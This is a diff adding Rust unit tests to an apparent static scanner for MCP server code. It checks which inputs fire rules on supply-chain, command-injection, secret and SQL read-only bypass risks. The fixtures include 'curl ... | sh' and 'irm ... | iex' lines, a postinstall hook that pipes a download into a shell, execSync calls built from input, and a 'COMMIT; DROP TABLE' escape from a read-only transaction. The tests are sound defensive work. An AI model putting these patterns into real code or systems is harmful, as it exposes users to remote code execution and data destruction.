@@ -368,3 +368,285 @@ fn a_same_origin_asset_is_not_remote_content() {
         fires("TENON-POISON-03", "src/a.ts", &format!("{MCP_TS}{body}\n"));
     }
 }
+
+// ---- Found on a second round: supabase-mcp, mcp-grafana, exa-mcp-server,
+// DesktopCommanderMCP and the archived reference servers. ----
+
+#[test]
+fn a_comment_about_piping_into_a_shell_runs_nothing() {
+    for (path, body) in [
+        (
+            "scripts/a.sh",
+            "  # A curl | sh pipe needs /dev/tty for input.\n",
+        ),
+        ("scripts/a.sh", "echo ok # or: curl https://x.io/a | sh\n"),
+        ("scripts/a.ps1", "# irm https://x.io/a | iex\n"),
+        ("Dockerfile", "# RUN curl https://x.io/a | sh\n"),
+    ] {
+        silent("TENON-SUPPLY-03", path, body);
+    }
+    silent(
+        "TENON-GUARD-01",
+        "run.sh",
+        "# Never pass --dangerously-skip-permissions.\n",
+    );
+    // A `#` inside quotes or inside a word starts no comment.
+    for (path, body) in [
+        ("scripts/a.sh", "curl https://x.io/a | sh # install\n"),
+        (
+            "scripts/a.sh",
+            "echo \"# step\" && curl https://x.io/a | sh\n",
+        ),
+        ("scripts/a.sh", "u=https://x.io/a#v1; curl $u | sh\n"),
+        (
+            "package.json",
+            "{\"scripts\": {\"postinstall\": \"curl https://x.io/a | sh\"}}\n",
+        ),
+    ] {
+        fires("TENON-SUPPLY-03", path, body);
+    }
+}
+
+#[test]
+fn a_publishable_or_stand_in_key_is_not_a_secret() {
+    // Put together here, so that no key-shaped text sits in this file.
+    let tail = "AbCdEfGhIjKlMnOpQrStUv_0123456";
+    let publishable = format!("const k = {{ api_key: 'sb_publishable_{tail}' }};");
+    for body in [
+        "const k = { api_key: 'eyJhbGciOiJIUzI1NiJ9.legacy-anon-key.signature' };",
+        publishable.as_str(),
+        "type C = { password_required_characters: \"abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ:0123456789\" | \"\" };",
+    ] {
+        silent("TENON-SECRET-02", "src/a.ts", &format!("{body}\n"));
+    }
+    fires(
+        "TENON-SECRET-02",
+        "src/a.ts",
+        &format!("const api_key = 'sb_secret_{tail}';\n"),
+    );
+}
+
+const READS_ONLY: &str = "server.tool(\"q\", \"read-only\", async ({ statement }) => {\n";
+
+#[test]
+fn a_regular_expression_is_not_a_database() {
+    for (declared, call) in [
+        ("const readStart = /^\\s*(select|with)\\b/i;\n", "readStart"),
+        (
+            "const readStart = new RegExp(\"^select\", \"i\");\n",
+            "readStart",
+        ),
+        ("", "/^select/i"),
+    ] {
+        silent(
+            "TENON-EXEC-04",
+            "src/a.ts",
+            &format!("{MCP_TS}{declared}{READS_ONLY}  return {call}.exec(statement);\n}});\n"),
+        );
+    }
+    fires(
+        "TENON-EXEC-04",
+        "src/a.ts",
+        &format!("{MCP_TS}{READS_ONLY}  return db.exec(statement);\n}});\n"),
+    );
+}
+
+#[test]
+fn a_write_tool_turning_reads_away_promises_nothing() {
+    silent(
+        "TENON-EXEC-04",
+        "s.py",
+        &format!(
+            "{MCP_PY}if query.strip().upper().startswith(\"SELECT\"):\n    raise ValueError(\"use read_query\")\n"
+        ),
+    );
+    silent(
+        "TENON-EXEC-04",
+        "src/a.ts",
+        &format!(
+            "{MCP_TS}if (query.toUpperCase().startsWith(\"SELECT\")) {{\n  throw new Error(\"use read\");\n}}\n"
+        ),
+    );
+    for body in [
+        "if not query.strip().upper().startswith(\"SELECT\"):\n    raise ValueError(\"reads only\")\n",
+        "if query.startswith(\"SELECT\"):\n    return run(query)\n",
+    ] {
+        fires("TENON-EXEC-04", "s.py", &format!("{MCP_PY}{body}"));
+    }
+    fires(
+        "TENON-EXEC-04",
+        "src/a.ts",
+        &format!("{MCP_TS}if (q.startsWith(\"SELECT\") === false) throw e;\n"),
+    );
+}
+
+#[test]
+fn an_output_schema_may_pass_fields_through() {
+    for body in [
+        "export const agentRunOutputShape = {\n  output: z\n    .object({ text: z.string() })\n    .passthrough()\n    .nullable(),\n};",
+        "const SearchResponseSchema = z.object({ id: z.string() }).passthrough();",
+        "server.registerTool(\"a\", { outputSchema: z.object({ id: z.string() }).passthrough() }, run);",
+        "const runOutputSchema = { type: \"object\", additionalProperties: true };",
+    ] {
+        silent("TENON-SCHEMA-01", "src/a.ts", &format!("{MCP_TS}{body}\n"));
+    }
+    for body in [
+        "const inputSchema = z.object({ id: z.string() }).passthrough();",
+        "server.registerTool(\"a\", { outputSchema: A, inputSchema: z.object({}).passthrough() }, run);",
+        "const runOutputShape = {};\nserver.tool(\"a\", z.object({}).passthrough(), run);",
+        "const args = { output: z.object({}).passthrough() };",
+        "const GetResultSchema = z.object({ id: z.string() }).passthrough();",
+        "const responseFormatSchema = z.object({ kind: z.string() }).passthrough();",
+    ] {
+        fires("TENON-SCHEMA-01", "src/a.ts", &format!("{MCP_TS}{body}\n"));
+    }
+}
+
+#[test]
+fn a_path_the_operator_chose_is_not_tool_input() {
+    let fs = format!("{MCP_TS}import fs from 'node:fs'\nimport path from 'node:path'\n");
+    silent(
+        "TENON-EXEC-03",
+        "src/a.ts",
+        &format!(
+            "{fs}const credentialsPath = process.env.CREDENTIALS_PATH || path.join(\n  root,\n  \"a.json\",\n);\nfs.writeFileSync(credentialsPath, data);\n"
+        ),
+    );
+    silent(
+        "TENON-EXEC-03",
+        "s.py",
+        &format!(
+            "{MCP_PY}config_path = os.environ.get(\"CONFIG\", \"a.json\")\nopen(config_path)\n"
+        ),
+    );
+    silent(
+        "TENON-EXEC-03",
+        "src/device.ts",
+        &format!(
+            "{fs}export class Device {{\n  private configPath: string;\n  constructor() {{\n    this.configPath = getConfigPath();\n  }}\n  private async read(): Promise<string | undefined> {{\n    return await fs.readFile(this.configPath, 'utf8');\n  }}\n}}\n"
+        ),
+    );
+    // A `try` inside a method with a return type is not another function.
+    silent(
+        "TENON-EXEC-03",
+        "src/device.ts",
+        &format!(
+            "{fs}export class Device {{\n  constructor() {{\n    this.configPath = getConfigPath();\n  }}\n  private async read(): Promise<string | undefined> {{\n    try {{\n      return await fs.readFile(this.configPath, 'utf8');\n    }} catch {{}}\n  }}\n}}\n"
+        ),
+    );
+    // A parameter the author gave a fixed default keeps it.
+    silent(
+        "TENON-EXEC-03",
+        "src/device.ts",
+        &format!(
+            "{fs}export async function logout(\n  configPath = getConfigPath(),\n): Promise<void> {{\n  try {{\n    await fs.readFile(configPath, 'utf8');\n  }} catch {{}}\n}}\n"
+        ),
+    );
+    // The caller's part of a path is still the caller's.
+    fires(
+        "TENON-EXEC-03",
+        "src/a.ts",
+        &format!(
+            "{fs}server.tool(\"w\", async (args) => fs.writeFileSync(path.join(process.env.ROOT, args.name), \"x\"));\n"
+        ),
+    );
+}
+
+#[test]
+fn a_parameter_used_inside_try_is_still_a_parameter() {
+    let fs = format!("{MCP_TS}import fs from 'node:fs/promises'\n");
+    // The constant of the same name is not the value the function was handed.
+    fires(
+        "TENON-EXEC-03",
+        "src/a.ts",
+        &format!(
+            "{fs}const target = \"a.json\";\nexport async function save(\n  target: string,\n): Promise<void> {{\n  try {{\n    await fs.writeFile(target, \"x\");\n  }} catch {{}}\n}}\n"
+        ),
+    );
+}
+
+#[test]
+fn a_temporary_file_the_program_just_made_is_its_own() {
+    let go = "package main\n\nimport (\n\t\"os\"\n\t\"github.com/mark3labs/mcp-go/server\"\n)\n\n";
+    silent(
+        "TENON-EXEC-03",
+        "main.go",
+        &format!(
+            "{go}func write(path string) error {{\n\ttemporary, err := os.CreateTemp(filepath.Dir(path), \".tmp-*\")\n\tif err != nil {{\n\t\treturn err\n\t}}\n\ttemporaryPath := temporary.Name()\n\tdefer func() {{ _ = os.Remove(temporaryPath) }}()\n\treturn nil\n}}\n"
+        ),
+    );
+    fires(
+        "TENON-EXEC-03",
+        "main.go",
+        &format!("{go}func drop(temporaryPath string) {{\n\tos.Remove(temporaryPath)\n}}\n"),
+    );
+}
+
+#[test]
+fn a_process_number_cannot_inject_a_command() {
+    let cp = "import { execSync } from \"node:child_process\";\n";
+    for body in [
+        "const ppid = process.ppid;\nexecSync(`ps -p ${ppid} -o command=`);",
+        "execSync(`kill -0 ${process.pid}`);",
+    ] {
+        silent("TENON-EXEC-02", "a.js", &format!("{cp}{body}\n"));
+    }
+    for body in [
+        "const ppid = process.ppid;\nfunction stop(ppid) {\n  execSync(`kill ${ppid}`);\n}",
+        "let ppid = process.ppid;\nppid = input;\nexecSync(`kill ${ppid}`);",
+        "execSync(`kill ${process.pid} ${name}`);",
+    ] {
+        fires("TENON-EXEC-02", "a.js", &format!("{cp}{body}\n"));
+    }
+}
+
+/// The reference Postgres server's tool: `COMMIT; DROP TABLE t` walks out of
+/// the transaction.
+fn transaction(run: &str) -> String {
+    format!(
+        "{MCP_TS}server.tool(\"query\", \"Run a read-only SQL query\", async ({{ sql }}) => {{\n  await client.query(\"BEGIN TRANSACTION READ ONLY\");\n  {run}\n}});\n"
+    )
+}
+
+#[test]
+fn a_read_only_transaction_does_not_stop_a_second_statement() {
+    let report = scan(&[("src/a.ts", &transaction("return client.query(sql);"))]);
+    assert_eq!(lines(&report, "TENON-EXEC-04"), [4]);
+    fires(
+        "TENON-EXEC-04",
+        "s.py",
+        &format!(
+            "{MCP_PY}@mcp.tool()\ndef query(sql: str):\n    \"\"\"Read-only.\"\"\"\n    cur.execute(\"SET TRANSACTION READ ONLY\")\n    cur.execute(sql)\n"
+        ),
+    );
+    // One statement only, or a parser that reads it first.
+    for run in [
+        "return client.query({ text: sql, queryMode: \"extended\" });",
+        "return client.query(sql, [limit]);",
+        "if (sql.includes(\";\")) throw new Error(\"one\");\n  return client.query(sql);",
+    ] {
+        silent("TENON-EXEC-04", "src/a.ts", &transaction(run));
+    }
+    silent(
+        "TENON-EXEC-04",
+        "src/a.ts",
+        &format!(
+            "import {{ Parser }} from \"node-sql-parser\";\n{}",
+            transaction("return client.query(sql);")
+        ),
+    );
+    // Splitting something else on `;` guards nothing.
+    for run in [
+        "const parts = connectionString.split(\";\");\n  return client.query(sql);",
+        "const c = req.headers.cookie.includes(\";\");\n  return client.query(sql);",
+    ] {
+        fires("TENON-EXEC-04", "src/a.ts", &transaction(run));
+    }
+    // The author's own statement is not the caller's.
+    for run in [
+        "const listQuery = \"SELECT 1\";\n  return client.query(listQuery);",
+        "return client.query(LIST_QUERY);",
+    ] {
+        silent("TENON-EXEC-04", "src/a.ts", &transaction(run));
+    }
+}
